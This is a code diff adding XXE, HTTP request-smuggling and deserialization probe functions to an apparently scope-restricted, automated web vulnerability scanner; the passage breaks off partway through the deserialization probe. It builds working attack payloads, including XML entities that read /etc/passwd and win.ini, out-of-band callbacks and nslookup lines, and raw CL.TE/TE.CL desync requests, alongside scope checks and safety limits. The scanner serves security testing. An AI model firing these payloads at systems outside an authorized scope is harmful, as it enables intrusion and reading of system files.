@@ -4,7 +4,8 @@ import { URL } from 'node:url';
 import { executeHttpTool, type HttpToolContext, type HttpToolParams, type HttpToolResult } from '../tools/http.js';
 import { parseHtmlDocument } from '../tools/recon-intel.js';
 import { redactUrl, sha256 } from '../crypto.js';
-import { classifyXssContext, extractDangerousXssPayloads, cspAllowsInlineExecution, sensitiveBodyInfo } from '../services/evidence-analysis.js';
+import { classifyXssContext, extractDangerousXssPayloads, cspAllowsInlineExecution, sensitiveBodyInfo, detectSerializedFormats, timingDifferentialSeparated } from '../services/evidence-analysis.js';
+import { buildRawHttpRequest, rawHttpExchange, rawTargetFromUrl, parseRawHttpResponses } from '../tools/adapters/raw-http-adapter.js';
 
 export interface TestObservation {
   status: 'candidate' | 'negative' | 'inconclusive' | 'blocked';
@@ -1910,6 +1911,459 @@ function redactReq(req: HttpToolParams): Record<string, unknown> {
   return { method: req.method ?? 'GET', url: redactUrl(req.url), headers: req.headers ? Object.fromEntries(Object.entries(req.headers).map(([k, v]) => [/authorization|cookie|api-key|token|secret/i.test(k) ? k : k, /authorization|cookie|api-key|token|secret/i.test(k) ? '[REDACTED]' : v])) : undefined, bodyPreview: req.body ? String(req.body).slice(0, 300) : undefined };
 }
 
+function replaceProbePlaceholders(template: string, values: Record<string, string>): string {
+  let out = template;
+  for (const [key, value] of Object.entries(values)) out = out.split(`{{${key}}}`).join(value);
+  return out;
+}
+
+// ---------------------------------------------------------------------------
+// 0.7.1 deterministic vulnerability classes
+// ---------------------------------------------------------------------------
+
+async function xxeScan(url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const method = String(args.method ?? 'POST').toUpperCase();
+  const endpoint = pathOf(url);
+  const baseHeaders: Record<string, string> = { ...((args.headers as Record<string, string> | undefined) ?? {}) };
+  if (!Object.keys(baseHeaders).some((k) => k.toLowerCase() === 'content-type')) baseHeaders['content-type'] = String(args.attack_content_type ?? 'application/xml');
+  const session = args.session ? String(args.session) : undefined;
+  const baselineBody = typeof args.baseline_body === 'string'
+    ? args.baseline_body
+    : typeof args.body === 'string' ? args.body : '<?xml version="1.0"?><root><data>driftBaseline</data></root>';
+  const entityXml = (value: string): string => `<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "${value}">]><root><data>&xxe;</data></root>`;
+  const sendXml = (body: string, extraHeaders: Record<string, string> = {}): Promise<HttpToolResult> => send(ctx, { method, url, headers: { ...baseHeaders, ...extraHeaders }, body, session, follow_redirects: false });
+  const baseline = await sendXml(baselineBody);
+  const baselineSig = /root:x:0:0:root:[^\n]{0,120}|daemon:x:1:1:[^\n]{0,120}|\[fonts\]|\[extensions\]/i.test(baseline.body ?? '');
+  const warnings: string[] = [];
+  let httpToken: { id: string; token: string; callbackUrl: string; expiresAt: string } | undefined;
+  let dnsToken: { id: string; token: string; fqdn: string; expiresAt: string } | undefined;
+  let dnsResponder: Record<string, unknown> | undefined;
+  if (ctx.oast) {
+    try {
+      const a = ctx.oast.allocate(ctx.taskId, { vulnClass: 'xxe', endpoint, method, parameter: '', location: 'body', notes: 'xxe_scan external entity HTTP OAST', createdByRole: ctx.role, createdBySession: ctx.sessionId ?? '' });
+      httpToken = a.token;
+      if (a.warning) warnings.push(a.warning);
+    } catch (err) { warnings.push(`HTTP OAST allocation unavailable: ${(err as Error).message}`); }
+    try {
+      const d = await ctx.oast.allocateDns(ctx.taskId, { vulnClass: 'xxe', endpoint, method, parameter: '', location: 'body', notes: 'xxe_scan external entity DNS OAST', createdByRole: ctx.role, createdBySession: ctx.sessionId ?? '' });
+      dnsToken = d.token;
+      dnsResponder = d.responder as unknown as Record<string, unknown>;
+      if (d.warning) warnings.push(d.warning);
+    } catch (err) { warnings.push(`DNS OAST allocation unavailable: ${(err as Error).message}`); }
+  }
+  const attacks: Array<{ kind: string; body: string; res: HttpToolResult }> = [];
+  const template = typeof args.attack_body_template === 'string' ? args.attack_body_template : null;
+  if (httpToken) {
+    const body = template
+      ? replaceProbePlaceholders(template, { CALLBACK_URL: httpToken.callbackUrl, TOKEN: httpToken.token, TOKEN_PATH: `/oast/callback/${httpToken.token}` })
+      : entityXml(httpToken.callbackUrl);
+    attacks.push({ kind: 'oast_http_entity', body, res: await sendXml(body) });
+  }
+  if (dnsToken) {
+    const body = template && /\{\{(?:DNS_FQDN|DNS_TOKEN|DNS_LOOKUP)\}\}/.test(template)
+      ? replaceProbePlaceholders(template, { DNS_FQDN: dnsToken.fqdn, DNS_TOKEN: dnsToken.token, DNS_LOOKUP: `nslookup ${dnsToken.fqdn}`, CALLBACK_URL: `http://${dnsToken.fqdn}/`, TOKEN: dnsToken.token })
+      : entityXml(`http://${dnsToken.fqdn}/`);
+    attacks.push({ kind: 'oast_dns_entity', body, res: await sendXml(body) });
+  }
+  // Separate classic in-band local-file entity probes using the existing traversal signature set.
+  for (const [kind, target] of [['file_etc_passwd', 'file:///etc/passwd'], ['file_win_ini', 'file:///c:/windows/win.ini']] as const) {
+    const fileBody = entityXml(target);
+    attacks.push({ kind, body: fileBody, res: await sendXml(fileBody) });
+  }
+  let httpInteractions: Awaited<ReturnType<NonNullable<HttpToolContext['oast']>['waitForInteractions']>>['interactions'] = [];
+  let dnsQueries: Awaited<ReturnType<NonNullable<HttpToolContext['oast']>['waitForDnsQueries']>>['queries'] = [];
+  const waitMs = Math.max(0, Math.min(8000, Number(args.wait_ms ?? args.waitMs ?? 800) || 0));
+  if (ctx.oast) {
+    const [hp, dp] = await Promise.all([
+      httpToken ? ctx.oast.waitForInteractions(ctx.taskId, httpToken.id, { timeoutMs: waitMs, pollMs: 80 }) : Promise.resolve(undefined),
+      dnsToken ? ctx.oast.waitForDnsQueries(ctx.taskId, dnsToken.id, { timeoutMs: waitMs, pollMs: 80 }) : Promise.resolve(undefined),
+    ]);
+    httpInteractions = hp?.interactions ?? [];
+    dnsQueries = dp?.queries ?? [];
+  }
+  const sigRe = /root:x:0:0:root:[^\n]{0,120}|daemon:x:1:1:[^\n]{0,120}|\[fonts\]|\[extensions\]/i;
+  let inBandHit: { kind: string; signature: string; bodyPreview: string } | null = null;
+  let parserErrorOnly = false;
+  for (const a of attacks) {
+    const body = a.res.body ?? '';
+    const sig = body.match(sigRe)?.[0];
+    if (sig && !baselineSig && !(baseline.body ?? '').includes(sig) && !a.body.includes(sig)) { inBandHit = { kind: a.kind, signature: sig, bodyPreview: body.slice(0, 400) }; break; }
+    if (/DOCTYPE|ENTITY|XML parser|SAXParse|ParseError/i.test(body) && !sig) parserErrorOnly = true;
+  }
+  const oastHit = httpInteractions.length > 0 || dnsQueries.length > 0;
+  const hit = Boolean(inBandHit) || oastHit;
+  const evidenceTrafficIds = [baseline.traffic_id, ...attacks.map((a) => a.res.traffic_id)].filter((x): x is string => Boolean(x));
+  const details: Record<string, unknown> = {
+    url, method, baselineStatus: baseline.status, parserErrorOnly,
+    inBand: inBandHit,
+    fileProbeResponses: attacks.filter((a) => a.kind.startsWith('file_')).map((a) => ({ kind: a.kind, status: a.res.status, bodyPreview: (a.res.body ?? '').slice(0, 300), trafficId: a.res.traffic_id })),
+    httpToken: httpToken ? { id: httpToken.id, token: httpToken.token, callbackUrl: httpToken.callbackUrl, expiresAt: httpToken.expiresAt } : null,
+    dnsToken: dnsToken ? { id: dnsToken.id, token: dnsToken.token, fqdn: dnsToken.fqdn, expiresAt: dnsToken.expiresAt } : null,
+    dnsResponder: dnsResponder ?? null,
+    oastTokenId: httpToken?.id ?? null, oastToken: httpToken?.token ?? null, callbackUrl: httpToken?.callbackUrl ?? null,
+    dnsTokenId: dnsToken?.id ?? null, fqdn: dnsToken?.fqdn ?? null,
+    interactions: httpInteractions, httpInteractions, dnsQueries, warnings,
+  };
+  let obs: TestObservation;
+  if (hit) {
+    const parts: string[] = [];
+    if (inBandHit) parts.push(`in-band external entity expansion returned local-file signature "${inBandHit.signature}" via ${inBandHit.kind} (absent from baseline)`);
+    if (httpInteractions.length) parts.push(`HTTP OAST callback recorded (${httpInteractions.length} interaction(s)) for token ${httpToken?.id}`);
+    if (dnsQueries.length) parts.push(`DNS OAST query recorded (${dnsQueries.length} query(ies)) for ${dnsToken?.fqdn}`);
+    obs = {
+      status: 'candidate', vulnClass: 'xxe', endpoint, method, parameter: '', confidence: 'high',
+      summary: `XXE candidate: ${parts.join('; ')}.`,
+      details, evidenceTrafficIds,
+      negativeControl: { baselineStatus: baseline.status, baselineTrafficId: baseline.traffic_id, baselineFileSignatureAbsent: !baselineSig, parserErrorsAloneRejected: true },
+    };
+  } else {
+    obs = {
+      status: 'negative', vulnClass: 'xxe', endpoint, method, parameter: '', confidence: 'low',
+      summary: `No XXE proof observed: baseline/attack XML sent with HTTP+${dnsToken ? '' : ' (DNS unavailable) '}DNS OAST external entities and classic in-band file entities; no local-file signature absent from baseline and no OAST interaction/query recorded${parserErrorOnly ? '. XML parser error/DOCTYPE mention was observed but is only an indicator, never proof' : ''}.`,
+      details, evidenceTrafficIds,
+      negativeControl: { baselineStatus: baseline.status, baselineTrafficId: baseline.traffic_id, parserErrorsAloneRejected: true },
+    };
+  }
+  return {
+    ok: true, action: 'xxe_scan', observations: [obs],
+    coverage: [{ endpoint, method, vulnClass: 'xxe', identity: ctx.agentName ?? ctx.role, parameter: '', location: 'body', authState: 'anonymous', methodology: 'xxe_scan', source: 'hunting:xxe_scan', status: hit ? 'candidate' : 'negative', result: inBandHit ? 'in-band-file-signature' : oastHit ? 'oast-entity-callback' : 'no-xxe-proof', notes: `http_token=${httpToken?.id ?? 'none'}; dns_token=${dnsToken?.id ?? 'none'}; wait_ms=${waitMs}`, evidenceTrafficIds }],
+    data: { ...details, hit, inBandHit, oastHit, evidenceTrafficIds, hint: hit ? 'Mint the matching signed OAST receipt artifact if OAST proof was used; attach fresh attack+baseline traffic IDs and the receipt artifact.' : 'Parser errors/DOCTYPE mentions are not proof. Record negative coverage or try another XML consumer/parameter.' },
+    text: obs.summary,
+  };
+}
+
+async function smugglingProbe(url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const target = rawTargetFromUrl(url);
+  if (!target) throw new Error('smuggling_probe requires an http(s) URL with explicit host/port');
+  const check = await ctx.scope.checkUrl(url);
+  if (!check.allowed || !check.pinnedAddress) {
+    ctx.onScopeViolation?.(url, check.reason || 'no validated pinned IP address');
+    throw new Error(`Scope violation: ${check.reason || 'no validated pinned IP address'}`);
+  }
+  const method = String(args.method ?? 'POST').toUpperCase().replace(/[^A-Z]/g, '') || 'POST';
+  const repeats = Math.min(5, Math.max(3, Number(args.repeats ?? 3) || 3));
+  const timeoutMs = Math.max(300, Math.min(4000, Number(args.timeout_ms ?? 1400) || 1400));
+  const quietMs = Math.max(80, Math.min(600, Number(args.quiet_ms ?? 160) || 160));
+  const canary = `drift-smuggle-${crypto.randomBytes(4).toString('hex')}`;
+  const origPath = target.basePath || '/';
+  const smuggledPath = `/${canary}`;
+  const smuggledReq = `POST ${smuggledPath} HTTP/1.1\r\nHost: ${target.hostHeader}\r\nContent-Length: 0\r\nConnection: keep-alive\r\n\r\n`;
+  const controlRaw = buildRawHttpRequest({ method, path: origPath, host: target.hostHeader, headers: { 'Content-Length': '0', 'Connection': 'keep-alive' }, body: '' });
+  const attackRawFor = (variant: 'clte' | 'tecl'): { raw: string; body: string; sentHeaders: Record<string, string> } => {
+    const body = variant === 'clte' ? `0\r\n\r\n${smuggledReq}` : `${smuggledReq.length.toString(16)}\r\n${smuggledReq}\r\n0\r\n\r\n`;
+    const cl = variant === 'clte' ? '4' : String(smuggledReq.length);
+    const sentHeaders = { 'Content-Length': cl, 'Transfer-Encoding': 'chunked', 'Connection': 'keep-alive' };
+    return { raw: buildRawHttpRequest({ method, path: origPath, host: target.hostHeader, headers: sentHeaders, body }), body, sentHeaders };
+  };
+  const samples: Array<{ variant: string; phase: 'attack' | 'control'; repeat: number; trafficId: string; firstByteMs: number | null; responses: number; statuses: number[]; canaryInFirst: boolean; canaryInSecond: boolean; error: string | null; responsePreview: string }> = [];
+  const trafficIds: string[] = [];
+  const makeRow = async (rawRequest: string, body: string, storedHeaders: Record<string, string>, phase: 'attack' | 'control', variant: string, repeat: number) => {
+    let release: (() => void) | undefined;
+    try {
+      if (ctx.governor) release = await ctx.governor.acquireRequest(ctx.taskId, target.hostname, ctx.signal);
+    } catch (err) { throw new Error((err as Error).message); }
+    try {
+      const res = await rawHttpExchange({
+        host: target.hostname, port: target.port, pinnedAddress: check.pinnedAddress, tls: target.tls, servername: target.hostname,
+        rejectUnauthorized: args.insecure_tls === true ? false : true, timeoutMs, maxResponseBytes: 32768, signal: ctx.signal,
+      }, rawRequest, { timeoutMs, quietMs }, { signal: ctx.signal });
+      const rawResp = res.data.toString('utf8');
+      const parsedResponses = parseRawHttpResponses(rawResp);
+      const statuses = parsedResponses.map((r) => r.status).filter((n): n is number => typeof n === 'number');
+      const firstSeg = parsedResponses[0]?.raw ?? '';
+      const secondSeg = parsedResponses.slice(1).map((r) => r.raw).join('\r\n');
+      const firstByteMs = res.firstByteMs ?? null;
+      const durationMs = firstByteMs !== null ? firstByteMs : res.durationMs;
+      const stored = {
+        ...storedHeaders,
+        'x-drift-smuggling-phase': phase,
+        'x-drift-smuggling-variant': variant,
+        'x-drift-smuggling-repeat': String(repeat),
+        'x-drift-smuggling-canary': canary,
+      };
+      const row = ctx.traffic.add({
+        taskId: ctx.taskId, role: ctx.role, method, url,
+        requestHeaders: stored, requestBody: body,
+        status: statuses[0] ?? null,
+        responseHeaders: { 'x-drift-smuggling-response-count': String(statuses.length), 'x-drift-smuggling-statuses': statuses.join(','), 'x-drift-smuggling-first-byte-ms': String(firstByteMs ?? -1) },
+        responseBody: rawResp.slice(0, 24000), responseTruncated: res.truncated || rawResp.length > 24000,
+        durationMs, error: res.error,
+        agentName: ctx.agentName ?? ctx.role, sessionId: ctx.sessionId ?? null, runId: ctx.runId ?? null, toolName: 'drift_test',
+      });
+      trafficIds.push(row.id);
+      samples.push({
+        variant, phase, repeat, trafficId: row.id, firstByteMs, responses: statuses.length, statuses,
+        canaryInFirst: firstSeg.includes(canary), canaryInSecond: secondSeg.includes(canary),
+        error: res.error, responsePreview: rawResp.replace(/\s+/g, ' ').slice(0, 400),
+      });
+    } finally {
+      try { release?.(); } catch { /* ignore */ }
+    }
+  };
+  // Conservative, bounded fresh-connection probes: CL.TE and TE.CL variants plus well-formed control.
+  for (let i = 0; i < repeats; i++) {
+    await makeRow(controlRaw, '', { 'Content-Length': '0', 'Connection': 'keep-alive' }, 'control', 'control', i + 1);
+    for (const variant of ['clte', 'tecl'] as const) {
+      const a = attackRawFor(variant);
+      await makeRow(a.raw, a.body, a.sentHeaders, 'attack', variant, i + 1);
+    }
+  }
+  const controlSamples = samples.filter((x) => x.phase === 'control');
+  const doubleResponse = samples.find((x) => x.phase === 'attack' && x.responses >= 2 && x.canaryInSecond && !x.canaryInFirst && x.error === null);
+  const controlsClean = controlSamples.length > 0 && controlSamples.every((x) => !x.canaryInSecond && x.responses <= 1);
+  const attackSamples = samples.filter((x) => x.phase === 'attack' && x.error === null && x.firstByteMs !== null);
+  const controlDurations = controlSamples.filter((x) => x.error === null && x.firstByteMs !== null).map((x) => x.firstByteMs!);
+  const timingPerVariant: Record<string, ReturnType<typeof timingDifferentialSeparated>> = {};
+  for (const variant of ['clte', 'tecl']) {
+    timingPerVariant[variant] = timingDifferentialSeparated(
+      attackSamples.filter((x) => x.variant === variant).map((x) => x.firstByteMs!),
+      controlDurations,
+      { minRepeats: 3, minDeltaMs: 200, minRatio: 1.5 },
+    );
+  }
+  const timingProofVariant = Object.entries(timingPerVariant).find(([, r]) => r.separated)?.[0] ?? null;
+  const desyncProof = Boolean(doubleResponse && controlsClean);
+  const hit = desyncProof || Boolean(timingProofVariant);
+  const endpoint = pathOf(url);
+  const evidenceTrafficIds = samples.map((x) => x.trafficId);
+  const provenBy = desyncProof ? 'second-unsolicited-response-canary' : timingProofVariant ? `repeatable-timing-differential:${timingProofVariant}` : null;
+  const details: Record<string, unknown> = {
+    url, method, canary, repeats, timeoutMs, quietMs, provenBy,
+    doubleResponseProof: desyncProof, timingProofVariant,
+    timingPerVariant, controlDurations, samples,
+    authorizationNote: 'Protocol-level smuggling probes run only on tasks with explicit scope authorization and operator approval/pre-approved state changes; limited to bounded fresh connections on the scoped URL.',
+    warning: 'Controlled raw CL.TE/TE.CL differential probes can be rejected differently by proxies/load balancers; only a repeatable timing separation or an unsolicited second canary response with a clean control is accepted, never a single anomaly.',
+  };
+  let obs: TestObservation;
+  if (hit) {
+    const proofText = desyncProof && doubleResponse
+      ? `unsolicited second response on the same connection contains unique canary path ${canary} (HTTP ${doubleResponse.statuses[1] ?? 'n/a'}) while the well-formed control produced ${controlSamples[0]?.responses ?? 0} response without canary`
+      : `repeatable timing differential: ${timingPerVariant[timingProofVariant!]?.reason}`;
+    obs = {
+      status: 'candidate', vulnClass: 'request_smuggling', endpoint, method, confidence: desyncProof ? 'high' : 'medium',
+      summary: `HTTP request smuggling/desync candidate (${provenBy}): ${proofText}.`,
+      details, evidenceTrafficIds,
+      negativeControl: { canary, controlResponses: controlSamples.map((c) => c.responses), controlMedianMs: timingPerVariant.clte.controlMedian, baselineTrafficIds: controlSamples.map((c) => c.trafficId) },
+    };
+  } else {
+    const hadErrors = attackSamples.length === 0 && samples.every((x) => x.error);
+    obs = {
+      status: hadErrors ? 'inconclusive' : 'negative', vulnClass: 'request_smuggling', endpoint, method, confidence: 'low',
+      summary: `No request smuggling proof: CL.TE/TE.CL conflict probes and well-formed controls over fresh pinned connections produced ${controlSamples.length} control sample(s) and ${attackSamples.length} attack sample(s); no unsolicited second canary response and no repeatable >=3-sample timing separation (single anomalies rejected).`,
+      details, evidenceTrafficIds,
+      negativeControl: { canary, controlResponses: controlSamples.map((c) => c.responses), controlMedianMs: timingPerVariant.clte.controlMedian, baselineTrafficIds: controlSamples.map((c) => c.trafficId) },
+    };
+  }
+  return {
+    ok: true, action: 'smuggling_probe', observations: [obs],
+    coverage: [{ endpoint, method, vulnClass: 'request_smuggling', identity: ctx.agentName ?? ctx.role, location: 'request', methodology: 'smuggling_probe', source: 'hunting:smuggling_probe', status: hit ? 'candidate' : 'negative', result: provenBy ?? 'no-desync-proof', notes: `canary=${canary}; repeats=${repeats}; fresh_connections=${samples.length}`, evidenceTrafficIds }],
+    data: { ...details, hit, evidenceTrafficIds, samples, hints: hit ? 'Attach all fresh attack and control traffic rows to the finding; verifier must reproduce the desync/timing with a fresh canary.' : 'No single-anomaly claim; record negative coverage or use a different scoped endpoint only if explicitly authorized.' },
+    text: obs.summary,
+  };
+}
+
+/** Build a benign, non-destructive serialized probe envelope for detection-first deserialization testing. */
+function serializedProbeBusinessBody(format: 'java' | 'php' | 'dotnet', token: string, marker: string): string {
+  // SAFETY CONSTRAINT: only harmless sentinel timing/OAST probes are generated. No reverse shells,
+  // no file-write gadgets, no destructive gadget chains and no uncontrolled execution payloads.
+  const payloadText = `drift-deserialization-probe:${marker}:${token}`;
+  if (format === 'php') {
+    const obj = `O:8:"stdClass":2:{s:5:"probe";s:${Buffer.byteLength(payloadText)}:"${payloadText}";s:3:"url";s:${Buffer.byteLength(token)}:"${token}";}`;
+    return obj;
+  }
+  const b64 = Buffer.from(payloadText, 'utf8').toString('base64');
+  if (format === 'dotnet') return `AAEAAAD///${b64}`;
+  return `rO0${b64}`;
+}
+
+async function deserializationProbe(urlArg: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const existing = ctx.traffic.list(ctx.taskId, { limit: 500 });
+  const trafficWithIndicator = existing.find((t) => detectSerializedFormats(`${t.url}\n${t.requestBody ?? ''}\n${Object.values(t.requestHeaders ?? {}).join('\n')}`).length > 0 && !t.url.includes('/oast/callback'));
+  const explicitBody = typeof args.body === 'string' ? args.body : typeof args.payload === 'string' ? args.payload : '';
+  const explicitIndicators = explicitBody ? detectSerializedFormats(explicitBody) : [];
+  const candidateTrafficIndicators = trafficWithIndicator ? detectSerializedFormats(`${trafficWithIndicator.url}\n${trafficWithIndicator.requestBody ?? ''}\n${Object.values(trafficWithIndicator.requestHeaders ?? {}).join('\n')}`) : [];
+  const indicators = explicitIndicators.length ? explicitIndicators : candidateTrafficIndicators;
+  if (!indicators.length) {
+    const endpoint = urlArg ? pathOf(urlArg) : '';
+    const msg = 'No serialized-object indicators (Java rO0, PHP O:/a:, .NET AAEAAAD///) were found in existing traffic or supplied payload; deserialization_probe is detection-first and did not send blind requests.';
+    const obs: TestObservation = {
+      status: 'negative', vulnClass: 'insecure_deserialization', endpoint, method: String(args.method ?? 'GET').toUpperCase(), confidence: 'low',
+      summary: msg, details: { detectionFirst: true, indicatorsFound: [], requestsSent: 0 }, evidenceTrafficIds: [], negativeControl: { blindProbingSkipped: true },
+    };
+    return { ok: true, action: 'deserialization_probe', observations: [obs], coverage: [{ endpoint, method: String(args.method ?? 'GET').toUpperCase(), vulnClass: 'insecure_deserialization', identity: ctx.agentName ?? ctx.role, methodology: 'deserialization_probe', source: 'hunting:deserialization_probe', status: 'negative', result: 'no-serialized-indicator', notes: 'detection-first; no active requests sent', evidenceTrafficIds: [] }], data: { detectionFirst: true, indicatorsFound: [], requestsSent: 0, hint: 'Capture/replay existing traffic containing a serialized object (or provide body with an indicator) before active probing.' }, text: msg };
+  }
+  const format = indicators[0]!.format;
+  const url = urlArg || trafficWithIndicator?.url || '';
+  if (!url) throw new Error('url is required for deserialization_probe when the indicator was supplied via args.body (or provide existing traffic row)');
+  const method = String(args.method ?? trafficWithIndicator?.method ?? 'POST').toUpperCase();
+  const endpoint = pathOf(url);
+  const baseHeaders: Record<string, string> = {};
+  if (args.headers && typeof args.headers === 'object') for (const [k, v] of Object.entries(args.headers as Record<string, unknown>)) baseHeaders[k] = String(v);
+  else if (trafficWithIndicator) {
+    for (const [k, v] of Object.entries(trafficWithIndicator.requestHeaders ?? {})) {
+      if (/^(authorization|cookie|proxy-authorization)$/i.test(k)) continue;
+      if (String(v).includes('[REDACTED]')) continue;
+      baseHeaders[k] = String(v);
+    }
+  }
+  if (!Object.keys(baseHeaders).some((k) => k.toLowerCase() === 'content-type')) baseHeaders['content-type'] = args.content_type ? String(args.content_type) : 'application/x-www-form-urlencoded';
+  const originalBody = explicitBody || trafficWithIndicator?.requestBody || indicators[0]!.sample;
+  const baselineBody = typeof args.baseline_body === 'string'
+    ? args.baseline_body
+    : (() => {
+      if (/^\s*[\[{]/.test(originalBody)) {
+        try {
+          const parsed = JSON.parse(originalBody);
+          const scrub = (v: unknown): unknown => {
+            if (typeof v === 'string') return detectSerializedFormats(v).length ? 'driftBaselineControl' : v;
+            if (Array.isArray(v)) return v.map(scrub);
+            if (v && typeof v === 'object') return Object.fromEntries(Object.entries(v as Record<string, unknown>).map(([k, val]) => [k, scrub(val)]));
+            return v;
+          };
+          return JSON.stringify(scrub(parsed));
+        } catch { /* fall through */ }
+      }
+      const sample = indicators[0]!.sample.trim();
+      return sample && originalBody.includes(sample) ? originalBody.split(sample).join('driftBaselineControl') : 'driftBaselineControl';
+    })();
+  const session = args.session ? String(args.session) : undefined;
+  const sendBody = (body: string, extraHeaders: Record<string, string> = {}): Promise<HttpToolResult> => send(ctx, { method, url, headers: { ...baseHeaders, ...extraHeaders }, body, session, follow_redirects: false });
+  const warnings: string[] = [];
+  let httpToken: { id: string; token: string; callbackUrl: string; expiresAt: string } | undefined;
+  let dnsToken: { id: string; token: string; fqdn: string; expiresAt: string } | undefined;
+  let dnsResponder: Record<string, unknown> | undefined;
+  if (ctx.oast) {
+    try {
+      const a = ctx.oast.allocate(ctx.taskId, { vulnClass: 'insecure_deserialization', endpoint, method, parameter: '', location: 'body', notes: 'deserialization_probe benign OAST sentinel', createdByRole: ctx.role, createdBySession: ctx.sessionId ?? '' });
+      httpToken = a.token;
+      if (a.warning) warnings.push(a.warning);
+    } catch (err) { warnings.push(`HTTP OAST allocation unavailable: ${(err as Error).message}`); }
+    try {
+      const d = await ctx.oast.allocateDns(ctx.taskId, { vulnClass: 'insecure_deserialization', endpoint, method, parameter: '', location: 'body', notes: 'deserialization_probe benign DNS OAST sentinel', createdByRole: ctx.role, createdBySession: ctx.sessionId ?? '' });
+      dnsToken = d.token; dnsResponder = d.responder as unknown as Record<string, unknown>;
+      if (d.warning) warnings.push(d.warning);
+    } catch (err) { warnings.push(`DNS OAST allocation unavailable: ${(err as Error).message}`); }
+  }
+  const repeats = Math.min(5, Math.max(3, Number(args.repeats ?? 3) || 3));
+  const waitMs = Math.max(0, Math.min(8000, Number(args.wait_ms ?? args.waitMs ?? 800) || 0));
+  const timingMarker = `drift_time_probe_${crypto.randomBytes(4).toString('hex')}`;
+  const template = typeof args.attack_body_template === 'string' ? args.attack_body_template : null;
+  const timingBody = template && /\{\{TIMING_MARKER\}\}/.test(template)
+    ? replaceProbePlaceholders(template, { TIMING_MARKER: timingMarker, SERIALIZED_INDICATOR: indicators[0]!.sample })
+    : serializedProbeBusinessBody(format, timingMarker, `drift-deser-timing-${timingMarker}`);
+  const httpProbeBody = template
+    ? replaceProbePlaceholders(template, { CALLBACK_URL: httpToken?.callbackUrl ?? '', TOKEN: httpToken?.token ?? '', TIMING_MARKER: timingMarker, SERIALIZED_INDICATOR: indicators[0]!.sample, DNS_FQDN: dnsToken?.fqdn ?? '', DNS_TOKEN: dnsToken?.token ?? '' })
+    : httpToken ? serializedProbeBusinessBody(format, httpToken.callbackUrl, `drift-deser-http-${httpToken.id}`) : null;
+  const dnsProbeBody = template && /\{\{(?:DNS_FQDN|DNS_TOKEN|DNS_LOOKUP)\}\}/.test(template)
+    ? replaceProbePlaceholders(template, { DNS_FQDN: dnsToken?.fqdn ?? '', DNS_TOKEN: dnsToken?.token ?? '', DNS_LOOKUP: dnsToken ? `nslookup ${dnsToken.fqdn}` : '', CALLBACK_URL: `http://${dnsToken?.fqdn ?? ''}/`, TIMING_MARKER: timingMarker, SERIALIZED_INDICATOR: indicators[0]!.sample })
+    : dnsToken ? serializedProbeBusinessBody(format, dnsToken.fqdn, `drift-deser-dns-${dnsToken.id}`) : null;
+  const controlResponses: HttpToolResult[] = [];
+  for (let i = 0; i < repeats; i++) controlResponses.push(await sendBody(baselineBody));
+  const timingResponses: HttpToolResult[] = [];
+  for (let i = 0; i < repeats; i++) timingResponses.push(await sendBody(timingBody, { 'x-drift-deserialization-phase': 'timing' }));
+  const httpProbeRes = httpProbeBody ? await sendBody(httpProbeBody, { 'x-drift-deserialization-phase': 'oast' }) : undefined;
+  const dnsProbeRes = dnsProbeBody ? await sendBody(dnsProbeBody, { 'x-drift-deserialization-phase': 'oast' }) : undefined;
+  let httpInteractions: Awaited<ReturnType<NonNullable<HttpToolContext['oast']>['waitForInteractions']>>['interactions'] = [];
+  let dnsQueries: Awaited<ReturnType<NonNullable<HttpToolContext['oast']>['waitForDnsQueries']>>['queries'] = [];
+  if (ctx.oast) {
+    const [hp, dp] = await Promise.all([
+      httpToken ? ctx.oast.waitForInteractions(ctx.taskId, httpToken.id, { timeoutMs: waitMs, pollMs: 80 }) : Promise.resolve(undefined),
+      dnsToken ? ctx.oast.waitForDnsQueries(ctx.taskId, dnsToken.id, { timeoutMs: waitMs, pollMs: 80 }) : Promise.resolve(undefined),
+    ]);
+    httpInteractions = hp?.interactions ?? [];
+    dnsQueries = dp?.queries ?? [];
+  }
+  const controlDurations = controlResponses.map((r) => Number(r.duration_ms ?? 0));
+  const timingDurations = timingResponses.map((r) => Number(r.duration_ms ?? 0));
+  const timing = timingDifferentialSeparated(timingDurations, controlDurations, { minRepeats: 3, minDeltaMs: 200, minRatio: 1.5 });
+  const oastHit = httpInteractions.length > 0 || dnsQueries.length > 0;
+  const hit = timing.separated || oastHit;
+  const evidenceTrafficIds = [...controlResponses, ...timingResponses, ...(httpProbeRes ? [httpProbeRes] : []), ...(dnsProbeRes ? [dnsProbeRes] : [])].flatMap(rawEvidence);
+  const stackTraceMentioned = [controlResponses, timingResponses, httpProbeRes ? [httpProbeRes] : [], dnsProbeRes ? [dnsProbeRes] : []].flat().some((r) => /deserializ|ObjectInputStream|readObject|unserialize|BinaryFormatter|TypeNameHandling/i.test(r.body ?? ''));
+  const details: Record<string, unknown> = {
+    url, method, format, indicatorsFound: indicators, detectionFirst: true, safetyBoundary: 'Benign timing/OAST sentinel envelopes only; no reverse shells, file-write gadgets, destructive gadget chains or uncontrolled execution payloads.',
+    repeats, timingMarker, controlDurations, timingDurations, timing, stackTraceMentioned,
+    httpToken: httpToken ? { id: httpToken.id, token: httpToken.token, callbackUrl: httpToken.callbackUrl, expiresAt: httpToken.expiresAt } : null,
+    dnsToken: dnsToken ? { id: dnsToken.id, token: dnsToken.token, fqdn: dnsToken.fqdn, expiresAt: dnsToken.expiresAt } : null,
+    dnsResponder: dnsResponder ?? null,
+    oastTokenId: httpToken?.id ?? null, oastToken: httpToken?.token ?? null, callbackUrl: httpToken?.callbackUrl ?? null,
+    dnsTokenId: dnsToken?.id ?? null, fqdn: dnsToken?.fqdn ?? null,
+    interactions: httpInteractions, httpInteractions, dnsQueries, warnings,
+    responses: { control: controlResponses.map(responseSummary), timing: timingResponses.map(responseSummary), httpProbe: httpProbeRes ? responseSummary(httpProbeRes) : null, dnsProbe: dnsProbeRes ? responseSummary(dnsProbeRes) : null },
+    evidenceTrafficIds,
+  };
+  let obs: TestObservation;
+  if (hit) {
+    const parts: string[] = [];
+    if (timing.separated) parts.push(`repeatable timing differential (${timing.reason})`);
+    if (httpInteractions.length) parts.push(`HTTP OAST callback recorded (${httpInteractions.length} interaction(s)) for token ${httpToken?.id}`);
